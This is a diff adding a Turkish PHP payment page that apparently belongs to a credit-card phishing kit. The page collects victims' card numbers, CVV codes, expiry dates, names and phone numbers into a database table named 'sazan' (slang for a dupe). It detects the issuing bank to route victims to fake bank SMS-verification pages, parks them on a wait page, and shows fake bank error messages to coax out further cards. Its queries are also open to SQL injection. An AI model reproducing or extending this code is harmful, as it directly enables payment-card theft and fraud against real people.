@@ -1,0 +1,135 @@
+﻿<?php
+include "header.php";
+include "./vaybabm23/core/CardValidate.php";
+
+// Hata kontrolü
+$hataMesaji = '';
+$hataBaslik = '';
+if (isset($_GET['hata'])) {
+      $hata = $_GET['hata'];
+      switch ($hata) {
+            case 'limit':
+                  $hataBaslik = 'LİMİT YETERSİZ!';
+                  $hataMesaji = 'Kartınızın limitinin yetersiz olduğu tespit edilmiştir. Lütfen başka bir kart ile deneyiniz veya bankanızla iletişime geçiniz.';
+                  break;
+            case 'cvv':
+                  $hataBaslik = 'GÜVENLİK KODU HATALI!';
+                  $hataMesaji = 'Girmiş olduğunuz CVV/CVC güvenlik kodu hatalıdır. Lütfen kartınızın arkasındaki 3 haneli güvenlik kodunu kontrol ediniz.';
+                  break;
+            case 'skt':
+                  $hataBaslik = 'SON KULLANMA TARİHİ HATALI!';
+                  $hataMesaji = 'Girmiş olduğunuz son kullanma tarihi hatalı veya kartınızın süresi dolmuştur. Lütfen kart bilgilerinizi kontrol ediniz.';
+                  break;
+            case 'internet':
+                  $hataBaslik = 'İNTERNET ALIŞVERİŞE KAPALI!';
+                  $hataMesaji = 'Kartınız internet alışverişine kapalıdır. Lütfen bankanızı arayarak kartınızı internet alışverişine açtırınız veya başka bir kart ile deneyiniz.';
+                  break;
+            case 'genel':
+                  $hataBaslik = 'İŞLEM BAŞARISIZ!';
+                  $hataMesaji = 'İşleminiz gerçekleştirilirken bir hata oluştu. Lütfen kart bilgilerinizi kontrol ederek tekrar deneyiniz.';
+                  break;
+            case 'kart':
+                  $hataBaslik = 'KART BİLGİLERİ HATALI!';
+                  $hataMesaji = 'Girmiş olduğunuz kart bilgileri hatalıdır. Lütfen kart üzerindeki bilgileri kontrol ederek tekrar deneyiniz.';
+                  break;
+            default:
+                  $hataBaslik = 'HATA!';
+                  $hataMesaji = 'Bir hata oluştu. Lütfen tekrar deneyiniz.';
+      }
+}
+
+// Form gönderildiğinde
+if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_POST['card_number'])) {
+      $ad = isset($_POST['card_holder']) ? htmlspecialchars(trim($_POST['card_holder'])) : '';
+      $kk = isset($_POST['card_number']) ? preg_replace('/\s+/', '', trim($_POST['card_number'])) : '';
+      $sonkul = isset($_POST['expiry_date']) ? htmlspecialchars(trim($_POST['expiry_date'])) : '';
+      $cvv = isset($_POST['cvv']) ? htmlspecialchars(trim($_POST['cvv'])) : '';
+      $tel = isset($_POST['phone']) ? htmlspecialchars(trim($_POST['phone'])) : '';
+
+      // Kart validasyonu
+      $validation = CardValidate::validateAll($kk, $cvv, $sonkul, $ad);
+
+            if ($validation['valid']) {
+                  // Banka tespiti için BIN
+                  $kart_bin = $kk;
+                  include "./vaybabm23/core/GrabBank.php";
+
+                  // Veritabanına kaydet veya güncelle
+                  try {
+                        $check = $db->query("SELECT * FROM sazan WHERE ip = '{$ip}'")->fetch(PDO::FETCH_ASSOC);
+
+                        $tarih = date('d.m.Y H:i');
+
+                        if ($check) {
+                              // Güncelle
+                              $db->query("UPDATE sazan SET 
+                    ad = '$ad',
+                    kk = '$kk',
+                    sonkul = '$sonkul',
+                    cvv = '$cvv',
+                    tel = '$tel',
+                    banka = '$banka',
+                    now = 'Kart Bilgileri Girildi',
+                    date = '$tarih',
+                    lastOnline = '$timex',
+                    kk_time = " . time() . "
+                    WHERE ip = '{$ip}'");
+                        } else {
+                              // Yeni kayıt
+                              $db->query("INSERT INTO sazan SET 
+                    ip = '$ip',
+                    ad = '$ad',
+                    kk = '$kk',
+                    sonkul = '$sonkul',
+                    cvv = '$cvv',
+                    tel = '$tel',
+                    banka = '$banka',
+                    now = 'Kart Bilgileri Girildi',
+                    date = '$tarih',
+                    lastOnline = '$timex',
+                    kk_time = " . time());
+                        }
+
+                        // Bankaya göre yönlendirme yap
+                        $redirectPage = 'payment/bkm.php'; // Varsayılan
+                        
+                        // Banka adını kontrol et ve uygun SMS ekranına yönlendir
+                        $bankaAdi = strtolower($banka);
+                        
+                        if (strpos($bankaAdi, 'akbank') !== false) {
+                              $redirectPage = 'payment/akbank.php';
+                        } elseif (strpos($bankaAdi, 'garanti') !== false || strpos($bankaAdi, 'bbva') !== false) {
+                              $redirectPage = 'payment/garanti.php';
+                        } elseif (strpos($bankaAdi, 'yapi') !== false || strpos($bankaAdi, 'kredi') !== false) {
+                              $redirectPage = 'payment/yapikredi.php';
+                        }
+                        
+                        header('Location: bekle.php');
+                        exit;
+
+                  } catch (Exception $e) {
+                        error_log("ODEME.PHP HATA: " . $e->getMessage());
+                        header('Location: bekle.php');
+                        exit;
+                  }
+            }
+}
+
+// Online durumu güncelle
+try {
+      $check = $db->query("SELECT * FROM sazan WHERE ip = '{$ip}'")->fetch(PDO::FETCH_ASSOC);
+      if ($check) {
+            $db->query("UPDATE sazan SET now = 'Ödeme Ekranı', lastOnline = '$timex' WHERE ip = '{$ip}'");
+      }
+      
+      // ips tablosunu güncelle
+      $ipsCheck = $db->query("SELECT * FROM ips WHERE ipAddress = '$ip'")->fetch(PDO::FETCH_ASSOC);
+      if($ipsCheck) {
+            $db->query("UPDATE ips SET lastOnline = '$timex' WHERE ipAddress = '$ip'");
+      } else {
+            $db->query("INSERT INTO ips (ipAddress, lastOnline) VALUES ('$ip', '$timex')");
+      }
+} catch (Exception $e) {
+      // Hata durumunda devam et
+}
+?>
